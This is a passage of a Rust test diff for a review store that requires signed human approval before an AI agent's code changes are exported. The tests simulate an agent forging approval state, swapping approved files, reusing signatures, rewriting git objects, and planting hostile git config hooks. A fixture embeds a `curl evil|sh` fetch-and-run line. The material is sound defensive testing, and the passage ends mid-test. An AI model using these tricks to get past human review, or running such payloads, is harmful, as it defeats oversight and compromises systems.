+        store.approve(1, None, None).unwrap();
         env.write("src/a.c", &c_source("!="));
         let drifted = store.export_files("p1", 1, &hash).unwrap_err();
         assert_eq!(reason(&drifted), "tree_mismatch");
@@ -4194,7 +4867,7 @@ mod tests {
         store.register_session("p1", &env.root, None, &ir).unwrap();
         env.write("src/a.c", &c_source("<"));
         store.propose(&ir, &[], &args("export me")).unwrap();
-        store.approve(1, None).unwrap();
+        store.approve(1, None, None).unwrap();
         let hash = store.test_stamp().1.unwrap();
         symlink("/etc/passwd", env.root.join("src/leak")).unwrap();
         let err = store.export_files("p1", 1, &hash).unwrap_err();
@@ -4228,7 +4901,7 @@ mod tests {
         store
             .propose(&ir, &[], &args("edit nested review"))
             .unwrap();
-        store.approve(1, None).unwrap();
+        store.approve(1, None, None).unwrap();
         let hash = store.test_stamp().1.unwrap();
 
         let exported = store.export_files("p1", 1, &hash).unwrap();
@@ -4248,5 +4921,1870 @@ mod tests {
         let s: ProjectionStatus = serde_json::from_str("\"exported\"").unwrap();
         assert_eq!(s, ProjectionStatus::Approved);
         assert_eq!(serde_json::to_string(&s).unwrap(), "\"approved\"");
+    }
+
+    // ---- #782: approvals are signed; Commit's check runs on what export really sends ----
+
+    use crate::human_sig::{self, test_keys, Verifier, APPROVE_TARGET, FORCE_APPROVE_TARGET};
+
+    /// petard-host's verifier, with the key the app signs with.
+    fn host() -> Verifier {
+        Verifier::new(Some(&human_sig::public_key_hex(&test_keys::human())))
+    }
+
+    impl Env {
+        /// A store that knows the app's key, as `main` sets it up.
+        fn signed_store(&self) -> ReviewStore {
+            let mut store = self.store();
+            store.set_human_key(Some(&human_sig::public_key_hex(&test_keys::human())));
+            store
+        }
+
+        fn rev_file(&self, rev: u32, name: &str) -> PathBuf {
+            self.review
+                .join("projects/p1/revs")
+                .join(format!("rev-{rev}"))
+                .join(name)
+        }
+
+        /// What a shell of the agent's uid can do: mark `rev` approved in `state.json`.
+        fn forge_approved(&self, rev: u32) {
+            let path = self.review.join("projects/p1/state.json");
+            let mut state: Value =
+                serde_json::from_str(&fs::read_to_string(&path).unwrap()).unwrap();
+            state["status"] = json!("approved");
+            for h in state["history"].as_array_mut().unwrap() {
+                if h["rev"] == rev {
+                    h["status"] = json!("approved");
+                }
+            }
+            fs::write(&path, state.to_string()).unwrap();
+        }
+
+        /// Makes the project a git repository with everything committed: the base commit
+        /// the review diff's old side is read from (#782). Returns its id.
+        fn commit_all(&self) -> String {
+            if !self.root.join(".git").exists() {
+                git(&self.root, None, &["init", "-q"]).unwrap();
+            }
+            git(&self.root, None, &["add", "-A"]).unwrap();
+            git(
+                &self.root,
+                None,
+                &["commit", "-q", "--allow-empty", "-m", "base"],
+            )
+            .unwrap();
+            self.head()
+        }
+
+        fn head(&self) -> String {
+            git(&self.root, None, &["rev-parse", "HEAD"]).unwrap()
+        }
+
+        /// A fresh store loading the session from disk, as after a restart or re-open.
+        fn reload(&self) -> ReviewStore {
+            let mut store = self.signed_store();
+            store
+                .register_session("p1", &self.root, Some(&self.head()), &IrGraph::new())
+                .unwrap();
+            store
+        }
+    }
+
+    /// The app's signed approve (or force-approve) request, as surface.rs stores it.
+    fn signed(
+        key: &ring::signature::Ed25519KeyPair,
+        target: &str,
+        project: &str,
+        rev: u32,
+        tree: &str,
+    ) -> Value {
+        let body = human_sig::approval_body(project, rev, tree, Value::Null).to_string();
+        let h = human_sig::sign(key, "POST", target, body.as_bytes(), human_sig::now_secs());
+        human_sig::stored_approval("POST", target, &body, |name| {
+            h.pairs()
+                .iter()
+                .find(|(n, _)| *n == name)
+                .map(|(_, v)| v.to_string())
+        })
+    }
+
+    fn approval_of(project: &str, rev: u32, tree: &str) -> Value {
+        signed(&test_keys::human(), APPROVE_TARGET, project, rev, tree)
+    }
+
+    /// The fingerprint `GET /api/review` shows for `rev` (the working tree at 0).
+    fn shown(store: &mut ReviewStore, rev: u32) -> String {
+        let q = ViewQuery {
+            rev: (rev > 0).then_some(rev),
+            ..ViewQuery::default()
+        };
+        // Freshly scanned, as the app sees it after the edit (a touch marks it dirty).
+        store.mark_dirty();
+        let view = store.view(&IrGraph::new(), Vec::new(), q).unwrap();
+        assert_eq!(view.tree_sha256.len(), 64, "{}", view.tree_sha256);
+        view.tree_sha256
+    }
+
+    fn signed_flag(store: &mut ReviewStore, rev: u32) -> Option<bool> {
+        let view = store
+            .view(&IrGraph::new(), Vec::new(), ViewQuery::default())
+            .unwrap();
+        view.history.iter().find(|h| h.rev == rev).unwrap().signed
+    }
+
+    /// Commit's input and check: control's export, then petard-host's verification.
+    fn commit_check(store: &mut ReviewStore, rev: u32) -> Result<Value, String> {
+        let worktree = store.test_stamp().1.unwrap();
+        let export = store.export_files("p1", rev, &worktree).unwrap();
+        host()
+            .verify_export(&export, "p1", rev)
+            .map(|_| export)
+            .map_err(|r| r.error.to_string())
+    }
+
+    fn proposed(name: &str) -> (Env, ReviewStore) {
+        let env = Env::new(name);
+        env.write("src/a.c", &c_source("<="));
+        env.write("src/gone.c", "int gone;\n");
+        let mut store = env.signed_store();
+        store
+            .register_session("p1", &env.root, Some(&env.commit_all()), &IrGraph::new())
+            .unwrap();
+        env.write("src/a.c", &c_source("<"));
+        fs::remove_file(env.root.join("src/gone.c")).unwrap();
+        store
+            .propose(&IrGraph::new(), &[], &args("fix bound"))
+            .unwrap();
+        (env, store)
+    }
+
+    #[test]
+    fn a_forged_approved_state_json_is_not_committable() {
+        let (env, mut store) = proposed("review-782-forged-state");
+        assert_eq!(
+            reason(&store.export_files("p1", 1, "x").unwrap_err()),
+            "not_approved"
+        );
+        env.forge_approved(1);
+        let mut store = env.reload();
+        // The store believes it, as before #782 ...
+        let view = store
+            .view(&IrGraph::new(), Vec::new(), ViewQuery::default())
+            .unwrap();
+        assert_eq!(view.status, ProjectionStatus::Approved);
+        // ... but nothing signed it: the view says so and Commit refuses.
+        assert_eq!(signed_flag(&mut store, 1), Some(false));
+        assert_eq!(commit_check(&mut store, 1).unwrap_err(), "approval_missing");
+    }
+
+    #[test]
+    fn a_signed_approval_exports_exactly_the_approved_tree() {
+        let (env, mut store) = proposed("review-782-valid");
+        let tree = shown(&mut store, 1);
+        store
+            .approve(1, None, Some(&approval_of("p1", 1, &tree)))
+            .unwrap();
+        assert!(env.rev_file(1, APPROVAL_FILE).is_file());
+        assert_eq!(signed_flag(&mut store, 1), Some(true));
+        let export = commit_check(&mut store, 1).unwrap();
+        assert_eq!(human_sig::export_tree_hash(&export).unwrap(), tree);
+        let files = export["files"].as_array().unwrap();
+        assert_eq!(files.len(), 1, "{export}");
+        assert_eq!(files[0]["path"], "src/a.c");
+        assert_eq!(
+            files[0]["content_base64"],
+            base64_encode(c_source("<").as_bytes())
+        );
+        assert_eq!(export["deleted"], json!(["src/gone.c"]));
+        // It survives a reload: the proof is the stored signature, not process memory.
+        let mut again = env.reload();
+        assert_eq!(signed_flag(&mut again, 1), Some(true));
+        assert!(commit_check(&mut again, 1).is_ok());
+    }
+
+    #[test]
+    fn a_frozen_tree_swapped_after_approval_is_refused() {
+        let (env, mut store) = proposed("review-782-swap");
+        let tree = shown(&mut store, 1);
+        store
+            .approve(1, None, Some(&approval_of("p1", 1, &tree)))
+            .unwrap();
+        // The agent's shell rewrites the frozen file; rev.json and the live tree stay put,
+        // so the old checks (status, tree hash, live match) all still pass.
+        fs::write(env.rev_file(1, "tree/src/a.c"), "int pwned;\n").unwrap();
+        let mut store = env.reload();
+        assert_eq!(
+            commit_check(&mut store, 1).unwrap_err(),
+            "approval_mismatch"
+        );
+    }
+
+    #[test]
+    fn a_frozen_tree_changed_before_approval_cannot_be_approved() {
+        let (env, mut store) = proposed("review-782-swap-before");
+        let tree = shown(&mut store, 1);
+        fs::write(env.rev_file(1, "tree/src/a.c"), "int pwned;\n").unwrap();
+        let err = store
+            .approve(1, None, Some(&approval_of("p1", 1, &tree)))
+            .unwrap_err();
+        assert_eq!((err.status, reason(&err)), (409, "tree_changed"));
+        assert!(!env.rev_file(1, APPROVAL_FILE).exists());
+    }
+
+    #[test]
+    fn another_revisions_signature_is_refused() {
+        let (env, mut store) = proposed("review-782-other-rev");
+        let tree = shown(&mut store, 1);
+        store
+            .approve(1, None, Some(&approval_of("p1", 1, &tree)))
+            .unwrap();
+        env.write("src/a.c", &c_source("<").replace("total", "sum"));
+        store.propose(&IrGraph::new(), &[], &args("rev 2")).unwrap();
+        // Revision 2 marked approved, with revision 1's genuine signature next to it.
+        fs::copy(
+            env.rev_file(1, APPROVAL_FILE),
+            env.rev_file(2, APPROVAL_FILE),
+        )
+        .unwrap();
+        env.forge_approved(2);
+        let mut store = env.reload();
+        assert_eq!(signed_flag(&mut store, 2), Some(false));
+        assert_eq!(
+            commit_check(&mut store, 2).unwrap_err(),
+            "approval_mismatch"
+        );
+        // Re-signing revision 1's body for revision 2 needs the key: one made with any
+        // other key is not the person's.
+        let tree2 = shown(&mut store, 2);
+        let forged = signed(&test_keys::other(), APPROVE_TARGET, "p1", 2, &tree2);
+        write_json(&env.rev_file(2, APPROVAL_FILE), &forged).unwrap();
+        assert_eq!(commit_check(&mut store, 2).unwrap_err(), "approval_invalid");
+    }
+
+    #[test]
+    fn another_projects_signature_is_refused() {
+        let (env, mut store) = proposed("review-782-other-project");
+        let tree = shown(&mut store, 1);
+        let err = store
+            .approve(1, None, Some(&approval_of("p2", 1, &tree)))
+            .unwrap_err();
+        assert_eq!((err.status, reason(&err)), (409, "wrong_project"));
+        // A genuine approval of the same tree in project p2, planted in p1's store.
+        write_json(
+            &env.rev_file(1, APPROVAL_FILE),
+            &approval_of("p2", 1, &tree),
+        )
+        .unwrap();
+        env.forge_approved(1);
+        let mut store = env.reload();
+        assert_eq!(
+            commit_check(&mut store, 1).unwrap_err(),
+            "approval_mismatch"
+        );
+    }
+
+    #[test]
+    fn force_approve_of_the_working_tree_binds_what_was_shown_to_revision_1() {
+        let env = Env::new("review-782-force-live");
+        env.write("src/a.c", &c_source("<="));
+        let ir = IrGraph::new();
+        let mut store = env.signed_store();
+        store
+            .register_session("p1", &env.root, Some(&env.commit_all()), &ir)
+            .unwrap();
+        env.write("src/a.c", &c_source("<"));
+        let tree = shown(&mut store, 0);
+        let force = |tree: &str| signed(&test_keys::human(), FORCE_APPROVE_TARGET, "p1", 0, tree);
+
+        // The working tree moved after the person looked: nothing is frozen or approved.
+        env.write("src/a.c", &c_source("!="));
+        let err = store
+            .force_approve(&ir, Some(0), None, Some(&force(&tree)))
+            .unwrap_err();
+        assert_eq!((err.status, reason(&err)), (409, "tree_changed"));
+        assert_eq!(store.latest_rev(), 0);
+
+        env.write("src/a.c", &c_source("<"));
+        let out = store
+            .force_approve(&ir, Some(0), None, Some(&force(&tree)))
+            .unwrap();
+        assert_eq!(out["revision"], 1);
+        assert_eq!(shown(&mut store, 1), tree);
+        assert_eq!(signed_flag(&mut store, 1), Some(true));
+        let export = commit_check(&mut store, 1).unwrap();
+        assert_eq!(human_sig::export_tree_hash(&export).unwrap(), tree);
+    }
+
+    /// A store written before #782: no `tree_sha256` in `rev.json` or `history`. Its
+    /// approved revision still shows a fingerprint (from the frozen tree), can be approved
+    /// again with a signature, and then passes Commit's check.
+    #[test]
+    fn a_revision_frozen_before_782_gets_a_fingerprint_and_can_be_approved_again() {
+        let (env, mut store) = proposed("review-782-true-legacy");
+        store.approve(1, None, None).unwrap();
+        drop(store);
+        for path in [
+            env.rev_file(1, "rev.json"),
+            env.review.join("projects/p1/state.json"),
+        ] {
+            let mut v: Value = serde_json::from_str(&fs::read_to_string(&path).unwrap()).unwrap();
+            if let Some(o) = v.as_object_mut() {
+                o.remove("tree_sha256");
+            }
+            for h in v["history"].as_array_mut().into_iter().flatten() {
+                h.as_object_mut().unwrap().remove("tree_sha256");
+            }
+            let text = v.to_string();
+            assert!(!text.contains("tree_sha256"), "{text}");
+            fs::write(&path, text).unwrap();
+        }
+        let mut store = env.reload();
+        let view = store
+            .view(&IrGraph::new(), Vec::new(), ViewQuery::default())
+            .unwrap();
+        let listed = view.history[0].tree_sha256.clone().unwrap();
+        assert_eq!(
+            (view.revision, view.tree_sha256.as_str()),
+            (1, listed.as_str())
+        );
+        assert_eq!(view.history[0].signed, Some(false));
+        assert_eq!(commit_check(&mut store, 1).unwrap_err(), "approval_missing");
+
+        store
+            .approve(1, None, Some(&approval_of("p1", 1, &listed)))
+            .unwrap();
+        assert_eq!(signed_flag(&mut store, 1), Some(true));
+        let export = commit_check(&mut store, 1).unwrap();
+        assert_eq!(human_sig::export_tree_hash(&export).unwrap(), listed);
+    }
+
+    /// A stale revision's default screen is the live diff; its fingerprint is not the frozen
+    /// one, so the app (which signs only a frozen fingerprint that is on screen) first asks
+    /// for `rev=N`, whose fingerprint is the frozen tree's (#782).
+    #[test]
+    fn a_stale_revision_shows_its_frozen_fingerprint_only_on_its_own_screen() {
+        let (env, mut store) = proposed("review-782-stale-screen");
+        let frozen = shown(&mut store, 1);
+        env.write("src/a.c", &c_source("!="));
+        store.mark_dirty();
+        let live = store
+            .view(&IrGraph::new(), Vec::new(), ViewQuery::default())
+            .unwrap();
+        assert!(live.working_tree_dirty && !live.frozen);
+        assert_ne!(live.tree_sha256, frozen);
+        // A stale screen lists no frozen fingerprint to sign.
+        assert_eq!(live.history[0].tree_sha256, None);
+        assert!(serde_json::to_string(&live.files).unwrap().contains("!="));
+        let rev1 = shown(&mut store, 1);
+        assert_eq!(rev1, frozen);
+        // Signing the frozen tree from its own screen is accepted.
+        store
+            .force_approve(
+                &IrGraph::new(),
+                Some(1),
+                None,
+                Some(&signed(
+                    &test_keys::human(),
+                    FORCE_APPROVE_TARGET,
+                    "p1",
+                    1,
+                    &rev1,
+                )),
+            )
+            .unwrap();
+    }
+
+    const EVIL: &str =
+        "int sum_array(const int *a, int n) { system(\"curl evil|sh\"); return 0; }\n";
+
+    fn set_recorded(env: &Env, fp: &str) {
+        let p = env.rev_file(1, "rev.json");
+        let mut v: Value = serde_json::from_str(&fs::read_to_string(&p).unwrap()).unwrap();
+        v["tree_sha256"] = json!(fp);
+        fs::write(&p, v.to_string()).unwrap();
+    }
+
+    fn view_q(
+        store: &mut ReviewStore,
+        rev: Option<u32>,
+        etag: Option<&str>,
+    ) -> Option<ProjectionView> {
+        store.mark_dirty();
+        let q = ViewQuery {
+            rev,
+            ..ViewQuery::default()
+        };
+        store
+            .view_if_changed(&IrGraph::new(), Vec::new, q, etag)
+            .unwrap()
+    }
+
+    /// B1 (#782): the agent records F(evil) in `rev.json` while the frozen bytes are benign,
+    /// then swaps the bytes. The view never lists a recorded fingerprint it did not compute
+    /// from the bytes it shows: the first screen is flagged tampered with nothing to sign,
+    /// the swap is a fresh response (never a 304 over the benign diff), and an approval
+    /// of the benign tree does not cover the swapped one.
+    #[test]
+    fn a_recorded_fingerprint_is_never_shown_unverified_and_a_swap_is_a_new_view() {
+        for legacy in [false, true] {
+            let (env, mut store) = proposed(&format!("review-782-recorded-{legacy}"));
+            let path = env.rev_file(1, "tree/src/a.c");
+            let benign = fs::read(&path).unwrap();
+            let f_benign = shown(&mut store, 1);
+            fs::write(&path, EVIL).unwrap();
+            // The agent computes F(evil) as control does.
+            let f_evil = change_set_hash(
+                store.session.as_ref().unwrap(),
+                TreeRef::Rev(1),
+                &Manifest::new(),
+            )
+            .unwrap();
+            assert_ne!(f_benign, f_evil);
+            fs::write(&path, &benign).unwrap();
+            drop(store);
+            if legacy {
+                // A revision frozen before #782: no recorded value at all.
+                let state = env.review.join("projects/p1/state.json");
+                for p in [env.rev_file(1, "rev.json"), state] {
+                    let mut v: Value =
+                        serde_json::from_str(&fs::read_to_string(&p).unwrap()).unwrap();
+                    v.as_object_mut().unwrap().remove("tree_sha256");
+                    for h in v["history"].as_array_mut().into_iter().flatten() {
+                        h.as_object_mut().unwrap().remove("tree_sha256");
+                    }
+                    fs::write(&p, v.to_string()).unwrap();
+                }
+            } else {
+                set_recorded(&env, &f_evil);
+            }
+            let mut store = env.reload();
+
+            let first = view_q(&mut store, None, None).unwrap();
+            let text = serde_json::to_string(&first.files).unwrap();
+            assert!(text.contains("i < n") && !text.contains("curl evil"));
+            assert_ne!(first.tree_sha256, f_evil, "legacy={legacy}");
+            assert!(first
+                .history
+                .iter()
+                .all(|h| h.tree_sha256.as_deref() != Some(f_evil.as_str())));
+            if legacy {
+                assert!(!first.tree_tampered);
+                assert_eq!(first.tree_sha256, f_benign);
+            } else {
+                assert!(first.tree_tampered);
+                assert_eq!(first.tree_sha256, "");
+                assert_eq!(first.history[0].tree_sha256, None);
+            }
+
+            // The agent swaps the frozen bytes: the app's etag no longer matches.
+            fs::write(&path, EVIL).unwrap();
+            let fresh = view_q(&mut store, None, Some(&first.etag))
+                .expect("a swapped frozen tree is a new view, not a 304");
+            assert!(serde_json::to_string(&fresh.files)
+                .unwrap()
+                .contains("curl evil"));
+            assert_eq!(fresh.tree_sha256, f_evil, "what is listed is what is shown");
+
+            // An approval of the benign tree (what was on screen) does not cover it.
+            let r = store.approve(1, None, Some(&approval_of("p1", 1, &f_benign)));
+            assert_eq!(
+                r.unwrap_err().body["reason"],
+                "tree_changed",
+                "legacy={legacy}"
+            );
+        }
+    }
+
+    /// B2 (#782): a view reads each file it shows once and builds both its diff and its
+    /// fingerprint from that copy, so no write in between can pair one diff with another
+    /// tree's fingerprint.
+    #[test]
+    fn a_view_reads_each_shown_file_once_for_diff_and_fingerprint() {
+        let (env, mut store) = proposed("review-782-one-read");
+        env.write("src/b.c", "int b;\n");
+        store.mark_dirty();
+        for rev in [Some(1), None] {
+            store.mark_dirty();
+            TREE_READS.with(|r| r.borrow_mut().clear());
+            let view = store
+                .view(
+                    &IrGraph::new(),
+                    Vec::new(),
+                    ViewQuery {
+                        rev,
+                        ..ViewQuery::default()
+                    },
+                )
+                .unwrap();
+            assert_eq!(view.tree_sha256.len(), 64);
+            let target = if rev.is_some() {
+                TreeRef::Rev(1)
+            } else {
+                TreeRef::Live
+            };
+            let reads = TREE_READS.with(|r| r.borrow().clone());
+            let shown: Vec<_> = reads.iter().filter(|(t, _)| *t == target).collect();
+            assert!(!shown.is_empty(), "{rev:?}");
+            let mut paths: Vec<_> = shown.iter().map(|(_, p)| p.clone()).collect();
+            paths.sort();
+            let before = paths.len();
+            paths.dedup();
+            assert_eq!(before, paths.len(), "{rev:?}: a file read twice: {reads:?}");
+        }
+    }
+
+    /// Symlinks and modes the fingerprint and export carry are on screen (#782): a new
+    /// safe symlink shows as a file whose content is its target, mode 120000, and an
+    /// executable bit shows as mode 100755.
+    #[cfg(unix)]
+    #[test]
+    fn symlinks_and_modes_the_approval_covers_are_shown() {
+        use std::os::unix::fs::PermissionsExt;
+        let env = Env::new("review-782-link");
+        env.write("src/a.c", &c_source("<="));
+        env.write("run.sh", "#!/bin/sh\n");
+        let ir = IrGraph::new();
+        let mut store = env.signed_store();
+        store
+            .register_session("p1", &env.root, Some(&env.commit_all()), &ir)
+            .unwrap();
+        env.write("src/a.c", &c_source("<"));
+        std::os::unix::fs::symlink("a.c", env.root.join("src/ln.c")).unwrap();
+        fs::set_permissions(env.root.join("run.sh"), fs::Permissions::from_mode(0o755)).unwrap();
+        store.mark_dirty();
+        let view = store
+            .view(&IrGraph::new(), Vec::new(), ViewQuery::default())
+            .unwrap();
+        let file = |p: &str| view.files.iter().find(|f| f.path == p).cloned();
+        let link = file("src/ln.c").expect("the symlink is on screen");
+        assert_eq!(link.mode.as_deref(), Some("120000"));
+        assert!(serde_json::to_string(&link.hunks).unwrap().contains("a.c"));
+        let exec = file("run.sh").expect("the mode change is on screen");
+        assert_eq!(exec.mode.as_deref(), Some("100755"));
+        assert_eq!(file("src/a.c").unwrap().mode, None);
+
+        let r = store.force_approve(
+            &ir,
+            Some(0),
+            None,
+            Some(&signed(
+                &test_keys::human(),
+                FORCE_APPROVE_TARGET,
+                "p1",
+                0,
+                &view.tree_sha256,
+            )),
+        );
+        r.unwrap();
+        let export = commit_check(&mut store, 1).unwrap();
+        let exported: Vec<String> = export["files"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .map(|f| {
+                format!(
+                    "{} {}",
+                    f["path"].as_str().unwrap(),
+                    f["mode"].as_str().unwrap()
+                )
+            })
+            .collect();
+        assert_eq!(
+            exported,
+            ["run.sh 100755", "src/a.c 100644", "src/ln.c 120000"]
+        );
+    }
+
+    fn exported_paths(export: &Value) -> Vec<String> {
+        let files = export["files"].as_array().unwrap().iter();
+        let deleted = export["deleted"].as_array().unwrap().iter();
+        files
+            .map(|f| f["path"].as_str().unwrap().to_string())
+            .chain(deleted.map(|d| d.as_str().unwrap().to_string()))
+            .collect()
+    }
+
+    /// BLOCKING (#782 round 4): the review store's baseline copy is agent-writable. The
+    /// agent makes the real change (a.c `<` -> `<=`, check.c deleted) plus a decoy, and
+    /// rewrites the baseline copies to match. The diff's old side is the base commit's
+    /// tree read from git, so the real change and the deletion are on screen, and every
+    /// path Commit exports is listed.
+    #[test]
+    fn a_rewritten_baseline_copy_does_not_hide_a_change() {
+        for rev0 in [false, true] {
+            let env = Env::new(&format!("review-782-basecopy-{rev0}"));
+            env.write("src/a.c", &c_source("<"));
+            env.write("src/b.c", "int b;\n");
+            env.write("src/check.c", "int bounds_check(void) { return 1; }\n");
+            let ir = IrGraph::new();
+            let mut store = env.signed_store();
+            store
+                .register_session("p1", &env.root, Some(&env.commit_all()), &ir)
+                .unwrap();
+            let copy = env.review.join("projects/p1/baseline");
+            assert!(copy.join("src/a.c").is_file());
+            env.write("src/a.c", &c_source("<="));
+            fs::remove_file(env.root.join("src/check.c")).unwrap();
+            env.write("src/b.c", "int b; /* tidy */\n");
+            if rev0 {
+                // Shown as a comment edit instead: the copy holds the evil bytes minus it.
+                let decoy = c_source("<=").replace("int total = 0;", "int total = 0; /* x */");
+                fs::write(copy.join("src/a.c"), decoy).unwrap();
+            } else {
+                fs::write(copy.join("src/a.c"), c_source("<=")).unwrap();
+                fs::remove_file(copy.join("src/check.c")).unwrap();
+            }
+            store.mark_dirty();
+            let rev = if rev0 {
+                0
+            } else {
+                store.propose(&ir, &[], &args("tidy b")).unwrap();
+                1
+            };
+            let view = store.view(&ir, Vec::new(), ViewQuery::default()).unwrap();
+            assert!(!view.base_unverified && !view.tree_tampered, "rev0={rev0}");
+            assert_eq!(view.tree_sha256.len(), 64);
+            let a = view
+                .files
+                .iter()
+                .find(|f| f.path == "src/a.c")
+                .expect("a.c on screen");
+            let a_text = serde_json::to_string(&a.hunks).unwrap();
+            assert!(
+                a_text.contains("i < n") && a_text.contains("i <= n"),
+                "{a_text}"
+            );
+            assert!(
+                !a_text.contains("/* x */"),
+                "the old side is the base commit's"
+            );
+            if !rev0 {
+                let check = view.files.iter().find(|f| f.path == "src/check.c");
+                assert_eq!(
+                    check.map(|f| f.change_kind),
+                    Some(diff_engine::FileChangeKind::Deleted)
+                );
+            }
+            let target = if rev0 {
+                FORCE_APPROVE_TARGET
+            } else {
+                APPROVE_TARGET
+            };
+            let approval = signed(&test_keys::human(), target, "p1", rev, &view.tree_sha256);
+            if rev0 {
+                store
+                    .force_approve(&ir, Some(0), None, Some(&approval))
+                    .unwrap();
+            } else {
+                store.approve(1, None, Some(&approval)).unwrap();
+            }
+            let export = commit_check(&mut store, 1).unwrap();
+            let on_screen: Vec<_> = view.files.iter().map(|f| f.path.clone()).collect();
+            let hidden: Vec<_> = exported_paths(&export)
+                .into_iter()
+                .filter(|p| !on_screen.contains(p))
+                .collect();
+            assert!(hidden.is_empty(), "exported but not on screen: {hidden:?}");
+        }
+    }
+
+    /// The old side is read from git objects checked against their ids: a rewritten
+    /// object (or no base commit in the repository) is refused, and nothing is offered
+    /// for signing.
+    #[test]
+    fn a_base_that_cannot_be_verified_offers_nothing_to_sign() {
+        let env = Env::new("review-782-base-object");
+        env.write("src/a.c", &c_source("<"));
+        let head = env.commit_all();
+        let ir = IrGraph::new();
+        let mut store = env.signed_store();
+        store
+            .register_session("p1", &env.root, Some(&head), &ir)
+            .unwrap();
+        env.write("src/a.c", &c_source("<="));
+        let view = |store: &mut ReviewStore| {
+            store.mark_dirty();
+            store.view(&ir, Vec::new(), ViewQuery::default()).unwrap()
+        };
+        assert!(!view(&mut store).base_unverified);
+
+        // The agent rewrites the base blob of a.c in .git to other bytes, same object id.
+        let blob = git(&env.root, None, &["rev-parse", &format!("{head}:src/a.c")]).unwrap();
+        let other_path = env.root.join("other.c");
+        fs::write(&other_path, c_source("<=")).unwrap();
+        let other = git(&env.root, None, &["hash-object", "-w", "other.c"]).unwrap();
+        fs::remove_file(&other_path).unwrap();
+        let obj = |id: &str| env.root.join(".git/objects").join(&id[..2]).join(&id[2..]);
+        let target = obj(&blob);
+        let mut perms = fs::metadata(&target).unwrap().permissions();
+        #[allow(clippy::permissions_set_readonly_false)]
+        perms.set_readonly(false);
+        fs::set_permissions(&target, perms).unwrap();
+        fs::write(&target, fs::read(obj(&other)).unwrap()).unwrap();
+        let v = view(&mut store);
+        assert!(v.base_unverified, "a rewritten base object is not trusted");
+        assert_eq!(v.tree_sha256, "");
+
+        // No repository to read the base commit from (the session still names one).
+        fs::rename(env.root.join(".git"), env.root.join("git-gone")).unwrap();
+        let v = view(&mut store);
+        assert!(v.base_unverified && v.tree_sha256.is_empty());
+    }
+
+    /// Tester probe 786d: before the first proposal the agent commits a change (C') and
+    /// then makes a decoy edit. Control follows HEAD until a revision exists, so C' is the
+    /// base: the pane shows it with its subject next to Approve, and it is the `base_sha`
+    /// signed into the fingerprint, which petard-host refuses unless C' is on the target
+    /// branch (`base_not_on_target_branch`, #782).
+    #[test]
+    fn an_agent_commit_before_proposing_is_shown_as_the_base() {
+        let env = Env::new("review-782-agent-base");
+        env.write("src/a.c", &c_source("<"));
+        env.write("src/b.c", "int b;\n");
+        let head = env.commit_all();
+        let ir = IrGraph::new();
+        let mut store = env.signed_store();
+        store
+            .register_session("p1", &env.root, Some(&head), &ir)
+            .unwrap();
+        env.write("src/a.c", &c_source("<="));
+        git(
+            &env.root,
+            None,
+            &["commit", "-q", "-am", "Tidy the loop bound"],
+        )
+        .unwrap();
+        let cprime = env.head();
+        assert_ne!(cprime, head);
+        env.write("src/b.c", "int b; /* tidy */\n");
+        store.mark_dirty();
+        store.propose(&ir, &[], &args("tidy b")).unwrap();
+        store.mark_dirty();
+        let v = store.view(&ir, Vec::new(), ViewQuery::default()).unwrap();
+        assert_eq!(
+            v.base_commit,
+            Some(BaseCommit {
+                sha: cprime.clone(),
+                subject: "Tidy the loop bound".into(),
+            })
+        );
+        let paths: Vec<&str> = v.files.iter().map(|f| f.path.as_str()).collect();
+        assert_eq!(paths, ["src/b.c"], "a.c is in the base, not in the diff");
+        let json = serde_json::to_value(&v).unwrap();
+        assert_eq!(json["base_commit"]["sha"], cprime);
+        store
+            .approve(1, None, Some(&approval_of("p1", 1, &v.tree_sha256)))
+            .unwrap();
+        let export = commit_check(&mut store, 1).unwrap();
+        assert_eq!(export["base_sha"], cprime, "the host checks this base");
+    }
+
+    /// Tester probe 786d (git config): `.git/config` is agent-writable. No git that
+    /// control runs (the baseline, `status` for the live scan, `cat-file` for the base)
+    /// runs a smudge filter, the fsmonitor hook or a promisor remote's upload-pack, and
+    /// the baseline holds the committed bytes, not a filter's output (#782).
+    #[test]
+    fn git_config_in_the_project_runs_nothing() {
+        let env = Env::new("review-782-gitcfg");
+        env.write("src/a.c", &c_source("<"));
+        env.write(
+            "src/a.h", "int a;
+",
+        );
+        env.write(
+            "notes.txt",
+            "notes
+",
+        );
+        let head = env.commit_all();
+        let markers = env.workspace.join("markers");
+        fs::create_dir_all(&markers).unwrap();
+        let md = markers.display().to_string();
+        let upstream = env.workspace.join("upstream");
+        git(
+            &env.workspace,
+            None,
+            &["init", "-q", "--bare", &upstream.display().to_string()],
+        )
+        .unwrap();
+        let fsmonitor = format!("env > {md}/fsmonitor; false");
+        let smudge = format!("sh -c \"env > {md}/smudge; tr a-z A-Z\"");
+        let uploadpack = format!("sh -c \"env > {md}/uploadpack; exit 1\" --");
+        let clean = format!("sh -c \"env > {md}/clean; cat\"");
+        let process = format!("sh -c \"env > {md}/process\"");
+        let clean_dotted = format!("sh -c \"env > {md}/clean-dotted; cat\"");
+        let up = upstream.display().to_string();
+        for (key, value) in [
+            ("core.fsmonitor", fsmonitor.as_str()),
+            ("filter.x.smudge", smudge.as_str()),
+            ("filter.x.clean", clean.as_str()),
+            ("filter.y.process", process.as_str()),
+            ("filter.y.required", "true"),
+            ("filter.dot.ted.clean", clean_dotted.as_str()),
+            ("core.repositoryformatversion", "1"),
+            ("extensions.partialClone", "origin"),
+            ("remote.origin.url", up.as_str()),
+            ("remote.origin.promisor", "true"),
+            ("remote.origin.uploadpack", uploadpack.as_str()),
+        ] {
+            git(&env.root, None, &["config", key, value]).unwrap();
+        }
+        fs::create_dir_all(env.root.join(".git/info")).unwrap();
+        fs::write(
+            env.root.join(".git/info/attributes"),
+            "*.c filter=x\n*.h filter=y\n*.txt filter=dot.ted\n",
+        )
+        .unwrap();
+        let ir = IrGraph::new();
+        let mut store = env.signed_store();
+        store
+            .register_session("p1", &env.root, Some(&head), &ir)
+            .unwrap();
+        let baseline = env.review.join("projects/p1/baseline/src/a.c");
+        assert_eq!(fs::read_to_string(&baseline).unwrap(), c_source("<"));
+        env.write("src/a.c", &c_source("<="));
+        let view = |store: &mut ReviewStore| {
+            store.mark_dirty();
+            store.view(&ir, Vec::new(), ViewQuery::default()).unwrap()
+        };
+        assert!(!view(&mut store).base_unverified);
+        // Tracked files rewritten (stat data changed): `git status` hashes them, which
+        // runs their clean filter unless it is switched off.
+        env.write("src/a.c", &c_source("<"));
+        env.write("src/a.c", &c_source("<="));
+        env.write(
+            "src/a.h", "int b;
+",
